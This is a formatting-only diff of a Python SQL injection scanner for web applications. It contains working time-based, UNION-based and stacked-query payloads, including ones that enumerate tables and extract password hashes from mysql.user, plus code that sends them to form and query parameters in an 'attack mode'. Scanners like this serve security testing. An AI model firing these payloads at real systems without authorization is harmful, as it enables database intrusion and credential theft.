@@ -68,12 +68,12 @@ SQLI_PAYLOADS_ERROR = [
 
 # ── Time-based payloads — attack mode only ────────────────────────
 SQLI_PAYLOADS_TIME = [
-    "'; WAITFOR DELAY '0:0:5'--",          # MSSQL
-    "1; SELECT SLEEP(5);--",               # MySQL
-    "1' AND SLEEP(5)--",                   # MySQL alternate
-    "'; SELECT pg_sleep(5)--",             # PostgreSQL
-    "1 AND 1=1 UNION SELECT SLEEP(5)--",   # combined
-    "1';WAITFOR DELAY '0:0:5'--",          # MSSQL no-space
+    "'; WAITFOR DELAY '0:0:5'--",  # MSSQL
+    "1; SELECT SLEEP(5);--",  # MySQL
+    "1' AND SLEEP(5)--",  # MySQL alternate
+    "'; SELECT pg_sleep(5)--",  # PostgreSQL
+    "1 AND 1=1 UNION SELECT SLEEP(5)--",  # combined
+    "1';WAITFOR DELAY '0:0:5'--",  # MSSQL no-space
 ]
 
 # ── UNION-based payloads — extract real data ──────────────────────
@@ -89,15 +89,30 @@ UNION_PAYLOADS = [
     ("1' UNION SELECT NULL,database(),NULL--", r"\w+"),
     ("1' UNION SELECT NULL,@@datadir,NULL--", r"/|:\\"),
     # Table enumeration (MySQL)
-    ("1' UNION SELECT NULL,GROUP_CONCAT(table_name),NULL FROM information_schema.tables WHERE table_schema=database()--", r"\w+"),
+    (
+        "1' UNION SELECT NULL,GROUP_CONCAT(table_name),NULL FROM information_schema.tables WHERE table_schema=database()--",
+        r"\w+",
+    ),
     # Table enumeration (PostgreSQL)
-    ("1' UNION SELECT NULL,string_agg(tablename,','),NULL FROM pg_tables WHERE schemaname='public'--", r"\w+"),
+    (
+        "1' UNION SELECT NULL,string_agg(tablename,','),NULL FROM pg_tables WHERE schemaname='public'--",
+        r"\w+",
+    ),
     # Table enumeration (MSSQL)
-    ("1' UNION SELECT NULL STRING_AGG(name,','),NULL FROM sysobjects WHERE xtype='U'--", r"\w+"),
+    (
+        "1' UNION SELECT NULL STRING_AGG(name,','),NULL FROM sysobjects WHERE xtype='U'--",
+        r"\w+",
+    ),
     # Column enumeration (MySQL)
-    ("1' UNION SELECT NULL,GROUP_CONCAT(column_name),NULL FROM information_schema.columns WHERE table_schema=database() LIMIT 1--", r"\w+"),
+    (
+        "1' UNION SELECT NULL,GROUP_CONCAT(column_name),NULL FROM information_schema.columns WHERE table_schema=database() LIMIT 1--",
+        r"\w+",
+    ),
     # Password hash extraction (MySQL)
-    ("1' UNION SELECT NULL,CONCAT(username,0x3a,password),NULL FROM mysql.user LIMIT 1--", r"\w+:.+"),
+    (
+        "1' UNION SELECT NULL,CONCAT(username,0x3a,password),NULL FROM mysql.user LIMIT 1--",
+        r"\w+:.+",
+    ),
     # PostgreSQL version
     ("1' UNION SELECT NULL,version(),NULL--", r"PostgreSQL"),
     # MSSQL version
@@ -151,11 +166,11 @@ SQL_ERROR_PATTERNS = [
 
 # Data leak patterns — indicate actual data extraction
 DATA_LEAK_PATTERNS = [
-    re.compile(r"\d+\.\d+\.\d+[-\d]*"),           # Version numbers
-    re.compile(r"root@|admin@|postgres@"),          # Database users
+    re.compile(r"\d+\.\d+\.\d+[-\d]*"),  # Version numbers
+    re.compile(r"root@|admin@|postgres@"),  # Database users
     re.compile(r"information_schema|pg_tables|sysobjects"),  # System tables
-    re.compile(r"CREATE TABLE|ALTER TABLE|DROP TABLE"),      # DDL
-    re.compile(r"SELECT.*FROM.*WHERE"),                      # SQL structure
+    re.compile(r"CREATE TABLE|ALTER TABLE|DROP TABLE"),  # DDL
+    re.compile(r"SELECT.*FROM.*WHERE"),  # SQL structure
 ]
 
 
@@ -211,13 +226,9 @@ class SQLiScanner(BaseScanner):
 
         for payload in active_payloads:
             if method == "GET":
-                resp = await self._request(
-                    client, "GET", url, params={param: payload}
-                )
+                resp = await self._request(client, "GET", url, params={param: payload})
             else:
-                resp = await self._request(
-                    client, "POST", url, data={param: payload}
-                )
+                resp = await self._request(client, "POST", url, data={param: payload})
 
             if resp is None:
                 continue
@@ -228,44 +239,49 @@ class SQLiScanner(BaseScanner):
             if has_error and not baseline_has_error:
                 # Secondary: check if error contains version/user info
                 has_data, data_match = self._check_data_leak(resp.text)
-                evidence = (
-                    f"SQL error triggered: '{error_match}'"
-                    + (f". Data leaked: '{data_match}'" if has_data else "")
+                evidence = f"SQL error triggered: '{error_match}'" + (
+                    f". Data leaked: '{data_match}'" if has_data else ""
                 )
 
-                self._add_finding(Vulnerability(
-                    name=f"SQL Injection via {method} parameter '{param}'",
-                    category="SQLi",
-                    severity=Severity.CRITICAL,
-                    url=url,
-                    method=method,
-                    parameter=param,
-                    payload=payload,
-                    evidence=evidence,
-                    description=(
-                        f"The parameter '{param}' is vulnerable to error-based "
-                        f"SQL injection. Injecting the payload triggered: "
-                        f"'{error_match}'. "
-                        + (f"Additional data leaked: '{data_match}'. " if has_data else "")
-                        + f"This indicates unsanitized input is passed to SQL queries."
-                    ),
-                    impact=(
-                        "An attacker can read, modify, or delete data in the "
-                        "database. In severe cases, this can lead to full server "
-                        "compromise via OS command execution through the database."
-                    ),
-                    recommendation=(
-                        "1. Use parameterized queries (prepared statements) for "
-                        "ALL database interactions.\n"
-                        "2. Use an ORM that handles parameterization automatically.\n"
-                        "3. Apply input validation (allowlists, not blocklists).\n"
-                        "4. Use the principle of least privilege for database "
-                        "accounts.\n"
-                        "5. Disable detailed error messages in production."
-                    ),
-                    confidence="high",
-                    raw_response_snippet=self._snippet(resp.text),
-                ))
+                self._add_finding(
+                    Vulnerability(
+                        name=f"SQL Injection via {method} parameter '{param}'",
+                        category="SQLi",
+                        severity=Severity.CRITICAL,
+                        url=url,
+                        method=method,
+                        parameter=param,
+                        payload=payload,
+                        evidence=evidence,
+                        description=(
+                            f"The parameter '{param}' is vulnerable to error-based "
+                            f"SQL injection. Injecting the payload triggered: "
+                            f"'{error_match}'. "
+                            + (
+                                f"Additional data leaked: '{data_match}'. "
+                                if has_data
+                                else ""
+                            )
+                            + "This indicates unsanitized input is passed to SQL queries."
+                        ),
+                        impact=(
+                            "An attacker can read, modify, or delete data in the "
+                            "database. In severe cases, this can lead to full server "
+                            "compromise via OS command execution through the database."
+                        ),
+                        recommendation=(
+                            "1. Use parameterized queries (prepared statements) for "
+                            "ALL database interactions.\n"
+                            "2. Use an ORM that handles parameterization automatically.\n"
+                            "3. Apply input validation (allowlists, not blocklists).\n"
+                            "4. Use the principle of least privilege for database "
+                            "accounts.\n"
+                            "5. Disable detailed error messages in production."
+                        ),
+                        confidence="high",
+                        raw_response_snippet=self._snippet(resp.text),
+                    )
+                )
                 return  # One finding per parameter is enough
 
         # ── UNION-based data extraction — attack mode only ──────
@@ -283,13 +299,9 @@ class SQLiScanner(BaseScanner):
         """Test UNION-based SQLi to extract actual data."""
         for payload, data_pattern in UNION_PAYLOADS:
             if method == "GET":
-                resp = await self._request(
-                    client, "GET", url, params={param: payload}
-                )
+                resp = await self._request(client, "GET", url, params={param: payload})
             else:
-                resp = await self._request(
-                    client, "POST", url, data={param: payload}
-                )
+                resp = await self._request(client, "POST", url, data={param: payload})
 
             if resp is None:
                 continue
@@ -298,54 +310,52 @@ class SQLiScanner(BaseScanner):
             match = re.search(data_pattern, resp.text)
             if match:
                 extracted = match.group(0)
-                self._add_finding(Vulnerability(
-                    name=(
-                        f"UNION-based SQL Injection via {method} "
-                        f"parameter '{param}'"
-                    ),
-                    category="SQLi",
-                    severity=Severity.CRITICAL,
-                    url=url,
-                    method=method,
-                    parameter=param,
-                    payload=payload,
-                    evidence=(
-                        f"UNION payload extracted data: '{extracted}'. "
-                        f"Pattern matched: {data_pattern}"
-                    ),
-                    description=(
-                        f"The parameter '{param}' is vulnerable to UNION-based "
-                        f"SQL injection. The UNION payload successfully extracted "
-                        f"database data: '{extracted}'. This confirms the attacker "
-                        f"can read arbitrary data from the database."
-                    ),
-                    impact=(
-                        "An attacker can extract any data from the database, "
-                        "including user credentials, personal information, "
-                        "and sensitive business data."
-                    ),
-                    recommendation=(
-                        "1. Use parameterized queries for ALL database interactions.\n"
-                        "2. Apply input validation (allowlists).\n"
-                        "3. Use the principle of least privilege for DB accounts.\n"
-                        "4. Implement database activity monitoring."
-                    ),
-                    confidence="high",
-                    raw_response_snippet=self._snippet(resp.text),
-                ))
+                self._add_finding(
+                    Vulnerability(
+                        name=(
+                            f"UNION-based SQL Injection via {method} "
+                            f"parameter '{param}'"
+                        ),
+                        category="SQLi",
+                        severity=Severity.CRITICAL,
+                        url=url,
+                        method=method,
+                        parameter=param,
+                        payload=payload,
+                        evidence=(
+                            f"UNION payload extracted data: '{extracted}'. "
+                            f"Pattern matched: {data_pattern}"
+                        ),
+                        description=(
+                            f"The parameter '{param}' is vulnerable to UNION-based "
+                            f"SQL injection. The UNION payload successfully extracted "
+                            f"database data: '{extracted}'. This confirms the attacker "
+                            f"can read arbitrary data from the database."
+                        ),
+                        impact=(
+                            "An attacker can extract any data from the database, "
+                            "including user credentials, personal information, "
+                            "and sensitive business data."
+                        ),
+                        recommendation=(
+                            "1. Use parameterized queries for ALL database interactions.\n"
+                            "2. Apply input validation (allowlists).\n"
+                            "3. Use the principle of least privilege for DB accounts.\n"
+                            "4. Implement database activity monitoring."
+                        ),
+                        confidence="high",
+                        raw_response_snippet=self._snippet(resp.text),
+                    )
+                )
                 return
 
         # ── Stacked queries detection — attack mode only ────────
         for payload in STACKED_PAYLOADS:
             start = time.time()
             if method == "GET":
-                resp = await self._request(
-                    client, "GET", url, params={param: payload}
-                )
+                resp = await self._request(client, "GET", url, params={param: payload})
             else:
-                resp = await self._request(
-                    client, "POST", url, data={param: payload}
-                )
+                resp = await self._request(client, "POST", url, data={param: payload})
             elapsed = time.time() - start
 
             if resp is None:
@@ -356,50 +366,55 @@ class SQLiScanner(BaseScanner):
             if not has_error and resp.status_code == 200:
                 # Check if response differs from baseline
                 baseline = await self._request(
-                    client, "GET" if method == "GET" else method, url,
+                    client,
+                    "GET" if method == "GET" else method,
+                    url,
                     params={param: original_value or "1"} if method == "GET" else None,
-                    data={param: original_value or "test"} if method == "POST" else None,
+                    data=(
+                        {param: original_value or "test"} if method == "POST" else None
+                    ),
                 )
                 if baseline and resp.text != baseline.text:
-                    self._add_finding(Vulnerability(
-                        name=(
-                            f"Stacked Queries SQL Injection via {method} "
-                            f"parameter '{param}'"
-                        ),
-                        category="SQLi",
-                        severity=Severity.CRITICAL,
-                        url=url,
-                        method=method,
-                        parameter=param,
-                        payload=payload,
-                        evidence=(
-                            f"Stacked query accepted without error. "
-                            f"Response differs from baseline. "
-                            f"Response time: {elapsed:.1f}s"
-                        ),
-                        description=(
-                            f"The parameter '{param}' accepts stacked SQL "
-                            f"queries. Multiple SQL statements can be executed "
-                            f"in a single request, allowing full database control."
-                        ),
-                        impact=(
-                            "Stacked queries allow executing arbitrary SQL "
-                            "statements, including INSERT, UPDATE, DELETE, "
-                            "and administrative commands."
-                        ),
-                        recommendation=(
-                            "1. Use parameterized queries.\n"
-                            "2. Disable multi-statement execution in DB driver.\n"
-                            "3. Apply strict input validation."
-                        ),
-                        confidence="high",
-                    ))
+                    self._add_finding(
+                        Vulnerability(
+                            name=(
+                                f"Stacked Queries SQL Injection via {method} "
+                                f"parameter '{param}'"
+                            ),
+                            category="SQLi",
+                            severity=Severity.CRITICAL,
+                            url=url,
+                            method=method,
+                            parameter=param,
+                            payload=payload,
+                            evidence=(
+                                f"Stacked query accepted without error. "
+                                f"Response differs from baseline. "
+                                f"Response time: {elapsed:.1f}s"
+                            ),
+                            description=(
+                                f"The parameter '{param}' accepts stacked SQL "
+                                f"queries. Multiple SQL statements can be executed "
+                                f"in a single request, allowing full database control."
+                            ),
+                            impact=(
+                                "Stacked queries allow executing arbitrary SQL "
+                                "statements, including INSERT, UPDATE, DELETE, "
+                                "and administrative commands."
+                            ),
+                            recommendation=(
+                                "1. Use parameterized queries.\n"
+                                "2. Disable multi-statement execution in DB driver.\n"
+                                "3. Apply strict input validation."
+                            ),
+                            confidence="high",
+                        )
+                    )
                     return
 
     async def scan(self) -> list[Vulnerability]:
         logger.info(
-            f"[{self.name}] Starting SQL injection scan "
-            f"(mode={self.mode})..."
+            f"[{self.name}] Starting SQL injection scan " f"(mode={self.mode})..."
         )
 
         if self._safe_only:
@@ -416,7 +431,9 @@ class SQLiScanner(BaseScanner):
                     if key in tested:
                         continue
                     tested.add(key)
-                    logger.debug(f"[{self.name}] Testing GET param '{param}' on {endpoint.url}")
+                    logger.debug(
+                        f"[{self.name}] Testing GET param '{param}' on {endpoint.url}"
+                    )
                     await self._test_param(client, endpoint.url, param, "GET")
 
             # Test ALL form fields (including hidden — SQLi doesn't care about type)
